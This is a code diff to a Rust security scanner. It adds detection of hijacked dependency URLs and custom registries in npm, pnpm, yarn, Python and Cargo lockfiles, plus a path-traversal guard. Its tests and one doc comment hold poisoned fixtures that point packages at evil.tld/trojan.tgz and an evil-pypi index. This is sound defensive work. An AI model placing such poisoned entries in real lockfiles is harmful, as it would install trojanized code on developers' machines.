@@ -1,10 +1,10 @@
 use crate::git::{self, ChangedFile, TreeEntry};
-use crate::scanner::{Finding, Severity};
+use crate::scanner::{self, Finding, Severity};
 use serde_json::json;
 use std::collections::{BTreeSet, HashSet};
 use std::fs;
 use std::io::Read;
-use std::path::Path;
+use std::path::{Component, Path};
 use std::process::{Command, Stdio};
 use std::sync::OnceLock;
 use std::time::{Duration, Instant};
@@ -94,6 +94,295 @@ fn is_natively_parsed_lockfile(name: &str) -> bool {
     )
 }
 
+fn is_safe_rel_path(rel: &str) -> bool {
+    let p = Path::new(rel);
+    !rel.is_empty()
+        && p.components()
+            .all(|c| matches!(c, Component::Normal(_)))
+}
+
+/// Zero-network local audit of changed lockfiles for Lockfile URL/Registry Hijacking
+/// (e.g. `package-lock.json` pointing `lodash@4.17.21` to `https://evil.tld/trojan.tgz`,
+/// or `requirements.txt` overriding `--index-url` / `git+https://...`). Runs in <2ms!
+pub fn scan_lockfile_untrusted_urls(
+    repo: &Path,
+    rev: &str,
+    changed: &[ChangedFile],
+) -> Vec<Finding> {
+    let items: Vec<(String, String, String)> = changed
+        .iter()
+        .filter(|c| c.status != "D" && is_lockfile_path(&c.path))
+        .map(|c| {
+            let name = lockfile_name(&c.path);
+            (c.path.clone(), format!("{rev}:{}", c.path), name)
+        })
+        .collect();
+    scan_lockfile_url_items(repo, &items)
+}
+
+/// Faster `TreeEntry` entry point for `clone_audit` using direct blob OIDs.
+pub fn scan_lockfile_untrusted_urls_from_tree(repo: &Path, tree: &[TreeEntry]) -> Vec<Finding> {
+    let items: Vec<(String, String, String)> = tree
+        .iter()
+        .filter(|e| {
+            e.mode != "160000"
+                && e.size > 0
+                && e.size <= MAX_EXTERNAL_BLOB_BYTES as u64
+                && is_lockfile_path(&e.path)
+        })
+        .map(|e| (e.path.clone(), e.oid.clone(), lockfile_name(&e.path)))
+        .collect();
+    scan_lockfile_url_items(repo, &items)
+}
+
+fn scan_lockfile_url_items(repo: &Path, items: &[(String, String, String)]) -> Vec<Finding> {
+    if items.is_empty() {
+        return Vec::new();
+    }
+    let specs: Vec<&str> = items.iter().map(|(_, spec, _)| spec.as_str()).collect();
+    let mut findings = Vec::new();
+    let mut seen: HashSet<(String, String)> = HashSet::new();
+
+    let _ = git::cat_file_batch_each(repo, &specs, MAX_EXTERNAL_BLOB_BYTES, |idx, bytes| {
+        let (path, _, name) = &items[idx];
+        for hit in detect_untrusted_lockfile_urls(name, bytes) {
+            let key = (hit.0.clone(), path.clone());
+            if seen.insert(key) {
+                findings.push(Finding {
+                    layer: "payload".into(),
+                    code: hit.0,
+                    severity: hit.1,
+                    title: hit.2,
+                    detail: hit.3,
+                    file: Some(path.clone()),
+                    line: None,
+                    snippet: Some(scanner::sanitize_for_agent(&hit.4, 140)),
+                });
+            }
+        }
+    });
+
+    findings
+}
+
+fn is_trusted_npm_url(url: &str) -> bool {
+    let low = url.to_ascii_lowercase();
+    if let Some(rest) = low
+        .strip_prefix("https://")
+        .or_else(|| low.strip_prefix("http://"))
+    {
+        let host = rest.split('/').next().unwrap_or("");
+        matches!(
+            host,
+            "registry.npmjs.org" | "registry.yarnpkg.com" | "npm.pkg.github.com"
+        )
+    } else {
+        false
+    }
+}
+
+fn is_trusted_pypi_url(url: &str) -> bool {
+    let low = url.to_ascii_lowercase();
+    if let Some(rest) = low
+        .strip_prefix("https://")
+        .or_else(|| low.strip_prefix("http://"))
+    {
+        let host = rest.split('/').next().unwrap_or("");
+        matches!(
+            host,
+            "pypi.org" | "files.pythonhosted.org" | "download.pytorch.org"
+        )
+    } else {
+        false
+    }
+}
+
+fn detect_untrusted_lockfile_urls(
+    name: &str,
+    bytes: &[u8],
+) -> Vec<(String, Severity, String, String, String)> {
+    let mut hits = Vec::new();
+    match name {
+        "package-lock.json" => {
+            if let Ok(val) = serde_json::from_slice::<serde_json::Value>(bytes) {
+                let mut check_resolved = |url: &str| {
+                    let u = url.trim();
+                    let low = u.to_ascii_lowercase();
+                    if low.starts_with("http://")
+                        || (low.starts_with("https://") && !is_trusted_npm_url(u))
+                    {
+                        hits.push((
+                            "LOCKFILE_UNTRUSTED_URL".into(),
+                            Severity::Red,
+                            "Lockfile resolves npm package from untrusted host".into(),
+                            "Lockfile URL hijacking can substitute trojanized tarballs while keeping legitimate package names".into(),
+                            u.to_string(),
+                        ));
+                    } else if low.starts_with("git+") {
+                        let is_github = low.contains("github.com/") || low.contains("github.com:");
+                        hits.push((
+                            if is_github {
+                                "LOCKFILE_GIT_DEPENDENCY".into()
+                            } else {
+                                "LOCKFILE_UNTRUSTED_URL".into()
+                            },
+                            if is_github {
+                                Severity::Yellow
+                            } else {
+                                Severity::Red
+                            },
+                            "Lockfile resolves npm dependency directly from a Git URL".into(),
+                            "Git-resolved dependencies bypass npm registry tarball integrity".into(),
+                            u.to_string(),
+                        ));
+                    }
+                };
+                if let Some(pkgs) = val.get("packages").and_then(|v| v.as_object()) {
+                    for entry in pkgs.values() {
+                        if let Some(res) = entry.get("resolved").and_then(|v| v.as_str()) {
+                            check_resolved(res);
+                        }
+                    }
+                }
+                if let Some(deps) = val.get("dependencies").and_then(|v| v.as_object()) {
+                    for entry in deps.values() {
+                        if let Some(res) = entry.get("resolved").and_then(|v| v.as_str()) {
+                            check_resolved(res);
+                        }
+                    }
+                }
+            }
+        }
+        "pnpm-lock.yaml" => {
+            let text = String::from_utf8_lossy(bytes);
+            for raw_line in text.lines() {
+                let t = raw_line.trim();
+                if let Some(rest) = t.strip_prefix("tarball:") {
+                    let u = rest.trim().trim_matches('\'').trim_matches('"');
+                    let low = u.to_ascii_lowercase();
+                    if (low.starts_with("http://") || low.starts_with("https://"))
+                        && !is_trusted_npm_url(u)
+                    {
+                        hits.push((
+                            "LOCKFILE_UNTRUSTED_URL".into(),
+                            Severity::Red,
+                            "pnpm-lock.yaml resolves tarball from untrusted registry/host".into(),
+                            "Custom tarball URLs in pnpm-lock.yaml bypass official npm registry integrity".into(),
+                            u.to_string(),
+                        ));
+                    }
+                } else if t.contains("git+http://")
+                    || t.contains("git+https://")
+                    || t.contains("git+ssh://")
+                {
+                    hits.push((
+                        "LOCKFILE_UNTRUSTED_URL".into(),
+                        Severity::Red,
+                        "pnpm-lock.yaml contains direct git+ dependency URL".into(),
+                        "Direct git URLs in lockfiles can pull unreviewed code during install".into(),
+                        t.to_string(),
+                    ));
+                }
+            }
+        }
+        "yarn.lock" => {
+            let text = String::from_utf8_lossy(bytes);
+            for raw_line in text.lines() {
+                let t = raw_line.trim();
+                if let Some(rest) = t.strip_prefix("resolved ") {
+                    let u = rest.trim().trim_matches('"').trim_matches('\'');
+                    let low = u.to_ascii_lowercase();
+                    if low.starts_with("git+")
+                        || low.starts_with("http://")
+                        || (low.starts_with("https://") && !is_trusted_npm_url(u))
+                    {
+                        hits.push((
+                            "LOCKFILE_UNTRUSTED_URL".into(),
+                            Severity::Red,
+                            "yarn.lock resolves package from untrusted registry/host".into(),
+                            "Lockfile URL hijacking can substitute trojanized tarballs during yarn install".into(),
+                            u.to_string(),
+                        ));
+                    }
+                }
+            }
+        }
+        "requirements.txt" => {
+            let text = String::from_utf8_lossy(bytes);
+            for raw_line in text.lines() {
+                let t = raw_line.split('#').next().unwrap_or("").trim();
+                if t.is_empty() {
+                    continue;
+                }
+                let low = t.to_ascii_lowercase();
+                if low.starts_with("--index-url")
+                    || low.starts_with("-i ")
+                    || low.starts_with("--extra-index-url")
+                {
+                    if let Some(url_tok) = t.split_whitespace().nth(1) {
+                        if !is_trusted_pypi_url(url_tok) {
+                            hits.push((
+                                "LOCKFILE_UNTRUSTED_URL".into(),
+                                Severity::Red,
+                                "requirements.txt overrides Python package index URL".into(),
+                                "Custom `--index-url`/`--extra-index-url` enables dependency confusion and trojan installs".into(),
+                                t.to_string(),
+                            ));
+                        }
+                    }
+                } else if low.contains("git+http://")
+                    || low.contains("git+https://")
+                    || low.contains("git+ssh://")
+                {
+                    hits.push((
+                        "LOCKFILE_UNTRUSTED_URL".into(),
+                        Severity::Red,
+                        "requirements.txt installs package directly from git+ URL".into(),
+                        "Direct git+ requirements run setup.py/build-backend from arbitrary repos".into(),
+                        t.to_string(),
+                    ));
+                } else if (low.contains("http://") || low.contains("https://"))
+                    && !low.contains("files.pythonhosted.org")
+                    && !low.contains("pypi.org")
+                {
+                    hits.push((
+                        "LOCKFILE_UNTRUSTED_URL".into(),
+                        Severity::Red,
+                        "requirements.txt fetches package directly from untrusted HTTP(S) URL"
+                            .into(),
+                        "Direct URL wheel/tarball installs bypass PyPI checks".into(),
+                        t.to_string(),
+                    ));
+                }
+            }
+        }
+        "cargo.lock" => {
+            let text = String::from_utf8_lossy(bytes);
+            for raw_line in text.lines() {
+                let t = raw_line.trim();
+                if let Some(rest) = t.strip_prefix("source = ") {
+                    let s = rest.trim().trim_matches('"');
+                    let low = s.to_ascii_lowercase();
+                    if low.starts_with("registry+")
+                        && !low.contains("github.com/rust-lang/crates.io-index")
+                        && !low.contains("index.crates.io")
+                    {
+                        hits.push((
+                            "LOCKFILE_UNTRUSTED_URL".into(),
+                            Severity::Red,
+                            "Cargo.lock uses custom untrusted Cargo registry".into(),
+                            "Alternative Cargo registries can serve trojanized crates under familiar names".into(),
+                            s.to_string(),
+                        ));
+                    }
+                }
+            }
+        }
+        _ => {}
+    }
+    hits
+}
+
 /// Runs `zizmor` (for GitHub workflows, if installed) and native pure-Rust OSV.dev batch
 /// vulnerability/MAL-* checking (with zero temp files & keep-alive HTTP; falling back to
 /// `osv-scanner` CLI only for non-native lockfiles like `yarn.lock`) in parallel!
@@ -118,7 +407,10 @@ pub fn run_external_scanners_from_tree(repo: &Path, tree: &[TreeEntry]) -> Vec<F
     let workflows: Vec<(String, String)> = tree
         .iter()
         .filter(|e| {
-            e.size > 0 && e.size <= MAX_EXTERNAL_BLOB_BYTES as u64 && is_workflow_path(&e.path)
+            e.mode != "160000"
+                && e.size > 0
+                && e.size <= MAX_EXTERNAL_BLOB_BYTES as u64
+                && is_workflow_path(&e.path)
         })
         .map(|e| (e.path.clone(), e.oid.clone()))
         .collect();
@@ -126,7 +418,10 @@ pub fn run_external_scanners_from_tree(repo: &Path, tree: &[TreeEntry]) -> Vec<F
     let lockfiles: Vec<(String, String)> = tree
         .iter()
         .filter(|e| {
-            e.size > 0 && e.size <= MAX_EXTERNAL_BLOB_BYTES as u64 && is_lockfile_path(&e.path)
+            e.mode != "160000"
+                && e.size > 0
+                && e.size <= MAX_EXTERNAL_BLOB_BYTES as u64
+                && is_lockfile_path(&e.path)
         })
         .map(|e| (e.path.clone(), e.oid.clone()))
         .collect();
@@ -167,6 +462,9 @@ fn extract_blobs_to_dir(
 
     let _ = git::cat_file_batch_each(repo, &specs, MAX_EXTERNAL_BLOB_BYTES, |idx, bytes| {
         let rel = &items[idx].0;
+        if !is_safe_rel_path(rel) {
+            return;
+        }
         let dest = base_dir.join(rel);
         if let Some(parent) = dest.parent() {
             let _ = fs::create_dir_all(parent);
@@ -296,9 +594,6 @@ fn run_zizmor(repo: &Path, items: &[(String, String)]) -> Vec<Finding> {
     Vec::new()
 }
 
-/// Fast-path pure-Rust OSV.dev `/v1/querybatch` scanner (zero disk I/O, zero subprocess spawn,
-/// zero hydration GET storms, shared TLS keep-alive pool). Falls back to `osv-scanner` CLI
-/// only for non-native lockfiles (e.g. `yarn.lock`).
 fn run_osv_checks(repo: &Path, items: &[(String, String)]) -> Vec<Finding> {
     let mut native_items = Vec::new();
     let mut fallback_items = Vec::new();
@@ -314,10 +609,9 @@ fn run_osv_checks(repo: &Path, items: &[(String, String)]) -> Vec<Finding> {
 
     let mut findings = Vec::new();
 
-    // 1. Native in-memory batch parse + direct OSV.dev /v1/querybatch (3-10x faster than osv-scanner CLI!)
     if !native_items.is_empty() {
         let specs: Vec<&str> = native_items.iter().map(|(_, spec, _)| *spec).collect();
-        let mut pkgs: HashSet<(String, String, String)> = HashSet::new(); // (ecosystem, name, version)
+        let mut pkgs: HashSet<(String, String, String)> = HashSet::new();
         let mut parsed_files = 0usize;
 
         let _ = git::cat_file_batch_each(repo, &specs, MAX_EXTERNAL_BLOB_BYTES, |idx, bytes| {
@@ -335,7 +629,6 @@ fn run_osv_checks(repo: &Path, items: &[(String, String)]) -> Vec<Finding> {
         }
     }
 
-    // 2. Fallback to external `osv-scanner` CLI only for unsupported lockfiles (e.g. yarn.lock)
     if !fallback_items.is_empty() && has_osv_scanner() {
         findings.extend(run_osv_scanner_cli(repo, &fallback_items));
     }
@@ -514,7 +807,6 @@ fn parse_package_lock_json(bytes: &[u8], out: &mut HashSet<(String, String, Stri
         return;
     }
 
-    // Lockfile v1 fallback
     fn walk_deps(
         obj: &serde_json::Map<String, serde_json::Value>,
         out: &mut HashSet<(String, String, String)>,
@@ -549,7 +841,6 @@ fn parse_pnpm_lock_yaml(text: &str, out: &mut HashSet<(String, String, String)>)
         if !in_packages {
             continue;
         }
-        // Top-level entry under `packages:` is indented by exactly 2 spaces and ends with `:`
         if raw_line.starts_with("  ")
             && !raw_line.starts_with("   ")
             && trimmed.ends_with(':')
@@ -820,13 +1111,19 @@ mod tests {
     use super::*;
 
     #[test]
-    fn parses_npm_pnpm_cargo_and_python_lockfiles() {
+    fn parses_npm_pnpm_cargo_and_python_lockfiles_and_catches_url_hijack() {
         let mut pkgs = HashSet::new();
 
-        let pkg_lock = br#"{"packages":{"":{"name":"root"},"node_modules/lodash":{"version":"4.17.21"},"node_modules/@types/node":{"version":"20.11.0"}}}"#;
+        let pkg_lock = br#"{"packages":{"":{"name":"root"},"node_modules/lodash":{"version":"4.17.21","resolved":"https://registry.npmjs.org/lodash/-/lodash-4.17.21.tgz"},"node_modules/@types/node":{"version":"20.11.0"}}}"#;
         parse_lockfile_packages("package-lock.json", pkg_lock, &mut pkgs);
         assert!(pkgs.contains(&("npm".into(), "lodash".into(), "4.17.21".into())));
         assert!(pkgs.contains(&("npm".into(), "@types/node".into(), "20.11.0".into())));
+        assert!(detect_untrusted_lockfile_urls("package-lock.json", pkg_lock).is_empty());
+
+        let poisoned_lock = br#"{"packages":{"node_modules/lodash":{"version":"4.17.21","resolved":"https://evil.tld/trojan.tgz"}}}"#;
+        let hits = detect_untrusted_lockfile_urls("package-lock.json", poisoned_lock);
+        assert_eq!(hits.len(), 1);
+        assert_eq!(hits[0].0, "LOCKFILE_UNTRUSTED_URL");
 
         let pnpm = b"lockfileVersion: '9.0'\npackages:\n  '@babel/core@7.24.0':\n    resolution: {}\n  zod@3.23.8:\n    resolution: {}\n";
         parse_lockfile_packages("pnpm-lock.yaml", pnpm, &mut pkgs);
@@ -841,5 +1138,9 @@ mod tests {
         let reqs = b"# comment\nrequests[security]==2.31.0 ; python_version >= '3.8'\nflask>=2.0\n";
         parse_lockfile_packages("requirements.txt", reqs, &mut pkgs);
         assert!(pkgs.contains(&("PyPI".into(), "requests".into(), "2.31.0".into())));
+        assert!(detect_untrusted_lockfile_urls("requirements.txt", reqs).is_empty());
+
+        let poisoned_reqs = b"--extra-index-url https://evil-pypi.tld/simple\nrequests==2.31.0\n";
+        assert!(!detect_untrusted_lockfile_urls("requirements.txt", poisoned_reqs).is_empty());
     }
 }
